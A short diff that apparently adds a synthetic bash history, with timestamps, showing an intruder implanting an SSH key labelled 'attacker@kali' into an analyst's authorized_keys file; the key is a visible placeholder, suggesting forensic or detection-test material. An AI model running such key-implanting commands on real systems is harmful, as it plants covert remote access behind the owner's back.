@@ -1,0 +1,6 @@
+#1780851000
+mkdir -p /home/analyst/.ssh
+#1780851010
+echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIAttackerImplantedKeyDataHere attacker@kali' >> /home/analyst/.ssh/authorized_keys
+#1780851020
+chmod 600 /home/analyst/.ssh/authorized_keys
